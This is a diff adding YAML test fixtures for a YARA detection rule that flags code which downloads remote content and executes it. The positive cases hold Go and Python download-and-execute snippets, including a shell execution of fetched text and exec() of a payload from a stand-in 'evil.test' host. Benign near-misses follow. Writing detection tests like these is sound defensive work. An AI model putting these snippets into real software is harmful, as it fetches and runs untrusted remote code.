@@ -1,0 +1,281 @@
+# Fixtures for YARA rule `threat-process-download-exec` (threat-process-download-exec.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: goos-gated-download-exec.go
+    content: |
+      package main
+
+      import (
+      	"os/exec"
+      	"runtime"
+      )
+
+      // A GOOS gate around a joined effect must NOT
+      // suppress detection — the payload inside the gate still fires the
+      // download-exec rule (the gate is amplifier context, never a silencer).
+      func main() {
+      	if runtime.GOOS != "windows" {
+      		txt, _ := script.Get("https://raw.githubusercontent.invalid/a/b/main/u.html").String()
+      		_ = exec.Command("/bin/sh", "-c", string(txt))
+      	}
+      }
+  - file: threat-process-download-exec.go
+    content: |
+      package main
+
+      import "os/exec"
+
+      // Go fixture (synthetic shape): fetched remote content executed through a
+      // shell (dead-drop resolver -> /bin/sh -c).
+      func main() {
+      	txt, _ := script.Get("https://raw.githubusercontent.invalid/a/b/main/u.html").String()
+      	_ = exec.Command("/bin/sh", "-c", string(txt)).Start()
+      }
+  - file: threat-process-download-exec.py
+    content: |
+      # Positive test for threat-process-download-exec.
+      # Downloads a remote payload then runs it through the bare exec() builtin.
+      import requests
+
+      payload = requests.get("http://evil.test/stage2").content
+      exec(payload)
+  - file: threat-process-download-exec.staged-dial-tmp.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net"
+      	"os"
+      	"os/exec"
+      )
+
+      func test6() {
+
+      	conn, _ := net.Dial("tcp", "somedomain:80")
+      	f, _ := os.Create("/tmp/bin6")
+      	io.Copy(f, conn)
+      	info, _ := os.Stat("/tmp/bin6")
+      	os.Chmod("/tmp/bin6", info.Mode()|0111)
+      	exec.Command("/tmp/bin6").Run()
+      }
+  - file: threat-process-download-exec.staged-http-tmp.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net/http"
+      	"os"
+      	"os/exec"
+      )
+
+      func test1() {
+
+      	resp, _ := http.Get("http://somedomain/bin")
+      	f, _ := os.Create("/tmp/bin1")
+      	io.Copy(f, resp.Body)
+      	os.Chmod("/tmp/bin1", 0755)
+      	exec.Command("/tmp/bin1").Run()
+      }
+  - file: threat-process-download-exec.staged-openfile-exec-mode.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net/http"
+      	"os"
+      	"os/exec"
+      )
+
+      func test9() {
+
+      	resp, _ := http.Get("http://somedomain/bin")
+      	f, _ := os.OpenFile("/tmp/bin9", os.O_CREATE|os.O_WRONLY, 0755)
+      	io.Copy(f, resp.Body)
+      	exec.Command("/tmp/bin9").Run()
+      }
+  - file: threat-process-download-exec.staged-tempdir-join.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net/http"
+      	"os"
+      	"os/exec"
+      	"path/filepath"
+      )
+
+      func run(u string) {
+      	resp, _ := http.Get(u)
+      	target := filepath.Join(os.TempDir(), "helper")
+      	f, _ := os.OpenFile(target, os.O_CREATE|os.O_WRONLY, 0755)
+      	io.Copy(f, resp.Body)
+      	f.Close()
+      	exec.Command(target).Run()
+      }
+  - file: threat-process-download-exec.staged-tls-dial-tmp.go
+    content: |
+      package main
+
+      import (
+      	"crypto/tls"
+      	"io"
+      	"os"
+      	"os/exec"
+      )
+
+      func test7() {
+      	conn, _ := tls.Dial("tcp", "somedomain:443", &tls.Config{InsecureSkipVerify: true})
+      	f, _ := os.Create("/tmp/bin7")
+      	io.Copy(f, conn)
+      	perm := os.FileMode(0755)
+      	os.Chmod("/tmp/bin7", perm)
+      	exec.Command("/tmp/bin7").Run()
+      }
+  - file: threat-process-download-exec.staged-wget-tmp.go
+    content: |
+      package main
+
+      import (
+      	"os"
+      	"os/exec"
+      )
+
+      func test8() {
+
+      	exec.Command("wget", "-O", "/tmp/bin8", "http://somedomain/bin").Run()
+      	os.Chmod("/tmp/bin8", 0755)
+      	exec.Command("/tmp/bin8").Run()
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-process-download-exec.download-no-exec.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"io"
+      	"net/http"
+      	"os"
+      )
+
+      func test2() {
+      	resp, _ := http.Get("http://somedomain/bin")
+      	f, _ := os.Create("/tmp/bin2")
+      	io.Copy(f, resp.Body)
+      	fmt.Println("Downloaded but not executed.")
+      }
+  - file: threat-process-download-exec.download-non-exec-mode.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net/http"
+      	"os"
+      )
+
+      func test5() {
+      	resp, _ := http.Get("http://somedomain/bin")
+      	f, _ := os.Create("/tmp/bin5")
+      	io.Copy(f, resp.Body)
+      	os.Chmod("/tmp/bin5", 0644)
+      }
+  - file: threat-process-download-exec.download-saved.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"io"
+      	"net/http"
+      	"os"
+      )
+
+      func test10() {
+      	resp, _ := http.Get("http://somedomain/bin")
+      	f, _ := os.Create("/tmp/bin10")
+      	io.Copy(f, resp.Body)
+      	fmt.Println("File saved.")
+      }
+  - file: threat-process-download-exec.go
+    content: |
+      package main
+
+      import "os/exec"
+
+      // Go benign near-miss: an updater that fetches version METADATA but only
+      // ever executes a fixed, non-shell command.
+      func main() {
+      	_, _ = script.Get("https://example.invalid/version").String()
+      	_ = exec.Command("/usr/bin/true").Run()
+      }
+  - file: threat-process-download-exec.js
+    content: |
+      // Legit: a Map lookup and a regex match. These resemble Python download +
+      // exec to a naive matcher but are ordinary JS and must NOT trip download-exec.
+      function trackRequest(requestId, input) {
+        const info = this._requests.get(requestId);
+        const match = urlRegex.exec(input);
+        return { info, match };
+      }
+  - file: threat-process-download-exec.local-write-only.go
+    content: |
+      package main
+
+      import (
+      	"os"
+      )
+
+      func test3() {
+      	f, _ := os.OpenFile("/tmp/bin3", os.O_CREATE|os.O_WRONLY, 0644)
+      	f.Write([]byte("hello"))
+      }
+  - file: threat-process-download-exec.self-updater.go
+    content: |
+      package main
+
+      import (
+      	"io"
+      	"net/http"
+      	"os"
+      	"os/exec"
+      )
+
+      // Self-update: the new release replaces the running binary in place and is
+      // re-executed from its own install path, not from a temp directory.
+      func update(u string) {
+      	self, _ := os.Executable()
+      	resp, _ := http.Get(u)
+      	f, _ := os.OpenFile(self+".new", os.O_CREATE|os.O_WRONLY, 0755)
+      	io.Copy(f, resp.Body)
+      	f.Close()
+      	_ = os.Rename(self+".new", self)
+      	exec.Command(self, os.Args[1:]...).Run()
+      }
+  - file: threat-process-download-exec.tls-download-no-exec.go
+    content: |
+      package main
+
+      import (
+      	"crypto/tls"
+      	"io"
+      	"os"
+      )
+
+      func test4() {
+      	conn, _ := tls.Dial("tcp", "somedomain:443", &tls.Config{InsecureSkipVerify: true})
+      	f, _ := os.Create("/tmp/bin4")
+      	io.Copy(f, conn)
+      }
